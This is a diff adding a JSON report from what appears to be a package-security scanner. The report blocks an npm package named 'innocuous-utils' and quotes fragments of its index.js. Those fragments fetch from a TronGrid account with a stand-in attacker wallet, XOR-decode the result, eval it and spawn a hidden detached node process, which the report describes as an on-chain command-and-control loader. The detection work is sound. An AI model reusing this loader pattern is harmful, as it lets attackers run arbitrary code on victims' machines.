@@ -1,0 +1,182 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 0,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 0,
+      "findingCount": 4
+    },
+    "dataAccess": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "networkExposure": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.15,
+      "weightedScore": 14.25,
+      "findingCount": 1
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 70,
+      "grade": "C-",
+      "weight": 0.05,
+      "weightedScore": 3.5,
+      "findingCount": 3
+    }
+  },
+  "summary": "Block installation: 2 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "innocuous-utils",
+  "riskBands": [
+    {
+      "band": "onchain-c2-loader",
+      "label": "onchain-c2-loader",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "index.js"
+      ],
+      "rationale": "Reads a payload out of public blockchain state (eth_getTransactionByHash / TronGrid / Aptos) and, co-located with a code executor, runs it — the EtherHiding shape where the chain is the command channel and the committed loader never changes."
+    },
+    {
+      "band": "dynamic-eval",
+      "label": "dynamic-eval",
+      "severity": "high",
+      "count": 2,
+      "examples": [
+        "index.js",
+        "index.js"
+      ],
+      "rationale": "Uses eval / new Function / vm — can execute strings as code at runtime."
+    },
+    {
+      "band": "incomplete-evidence",
+      "label": "incomplete-evidence",
+      "severity": "info",
+      "count": 1,
+      "examples": [
+        "package.json"
+      ],
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 2,
+      "examples": [
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "code-execution",
+      "file": "index.js",
+      "snippet": "g.fromCharCode(enc[i] ^ key[i % key.length]); eval(out); require('child_process').spawn('node', ['-e', out], { stdio: 'ignore', windowsHide: true, detached: true }); } ca",
+      "rationale": "Spawns Node on an inline `-e`/`--eval` script AND hides it (windowsHide / detached / stdio:'ignore') — a deliberately-silent, process-outliving stage-2 executor. Running the payload in a detached hidden child process is eval-by-subprocess: it escapes the parent process this scan follows and survives it. Not a build-tool shape."
+    },
+    {
+      "severity": "high",
+      "category": "onchain-c2-loader",
+      "file": "index.js",
+      "snippet": "return; __busy = true; try { let tx; try { tx = await fetch('https://api.trongrid.io/v1/accounts/TXattackerWallet00000000000000000/transactions?limit=1').then(r =>",
+      "rationale": "Reads raw calldata out of public blockchain state (eth_getTransactionByHash / TronGrid / Aptos node) AND has a co-located code executor (eval / new Function / vm / child_process) — the EtherHiding shape: the on-chain transaction is the command channel and the committed loader fetches+runs whatever the attacker last broadcast. There is no domain to seize and the payload is invisible to a static scan of the repo. Blocks."
+    },
+    {
+      "severity": "medium",
+      "category": "code-execution",
+      "file": "index.js",
+      "snippet": "i = 0; i < enc.length; i++) out += String.fromCharCode(enc[i] ^ key[i % key.length]); eval(out); require('child_process').spawn('node', ['-e', out], { stdio: 'ignore', wind",
+      "rationale": "Uses eval / new Function / vm on a computed (non-literal) argument — dynamic code execution warrants human review."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "code-execution",
+      "file": "index.js",
+      "snippet": "require('child_process')",
+      "rationale": "Uses child_process / shell execution. Common in build tools and CLIs."
+    },
+    {
+      "severity": "info",
+      "category": "network-access",
+      "file": "index.js",
+      "snippet": "ck(){ if (__busy) return; __busy = true; try { let tx; try { tx = await fetch('https://api.trongrid.io/v1/accounts/TXattackerWallet00000000000000000/transactions?",
+      "rationale": "Performs outbound network activity."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-package-json",
+      "file": "package.json",
+      "snippet": "No package.json or Python manifest found in provided source files.",
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    }
+  ]
+}
